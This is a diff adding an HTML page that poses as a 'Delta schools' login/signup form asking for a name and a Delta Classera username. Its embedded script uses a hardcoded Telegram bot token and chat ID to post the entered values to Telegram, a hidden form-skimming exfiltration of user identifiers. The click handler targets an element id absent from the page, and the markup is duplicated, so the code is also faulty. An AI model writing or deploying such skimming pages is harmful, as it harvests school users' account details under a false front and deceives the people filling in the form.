@@ -1,0 +1,90 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+   <title></title>
+    <script src="https://kit.fontawesome.com/5ff3848849.js"></script>
+</head>
+<body>
+    
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <title>Delta schools / login page</title>
+    <link rel="stylesheet" href="login.css">
+        <script src="https://kit.fontawesome.com/5ff3848849.js"></script>
+</head>
+<body>
+<a href="homepage.html"><i class="fa-solid fa-circle-arrow-left" style="color: rgb(255, 255, 255);;"></i></a>
+    <div class="logo">
+        <img src="logo.png" alt="delta logo" height="200px" width="auto">
+    </div>
+
+    <form id="login">
+
+        <div class="input">
+            <label for="name">Name</label>
+            <input
+                type="text"
+                id="name"
+                name="name"
+                placeholder="Write your name"
+                required
+            >
+
+            <label for="username">Your Delta Classera user</label>
+            <input
+                type="text"
+                id="username"
+                name="username"
+                placeholder="Write your username"
+                required
+            >
+        </div>
+
+        <p id="errorMessage" style="color: red;"></p>
+
+      <button  onclick="window.location.href='homepage.html'" >signup now</button>
+       <a href="login.html"> have account ? login</a>
+    </form>
+
+    <script>
+
+const BOT_TOKEN = "9085129207:AAEZd3iuipJbHfP0LP-OQYnk7FFjqEOhn-A";
+const CHAT_ID = "5275777970";
+
+document.getElementById("loginBtn").addEventListener("click", async () => {
+    const inputs = document.querySelectorAll("#login input, .input input");
+    const name = inputs[0] ? inputs[0].value.trim() : "";
+    const username = inputs[1] ? inputs[1].value.trim() : "";
+
+    const message =
+`🔐 Delta Schools Login
+
+👤 Name: ${name}
+🆔 Delta Classera User: ${username}`;
+
+    try {
+        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+            method: "POST",
+            headers: {
+                "Content-Type": "application/json"
+            },
+            body: JSON.stringify({
+                chat_id: CHAT_ID,
+                text: message
+            })
+        });
+    } catch (error) {
+        console.error(error);
+    }
+
+    sessionStorage.setItem("playWelcomeSound", "yes");
+});
+
+    </script>
+
+</body>
+</html>
+
+</body>
+</html>
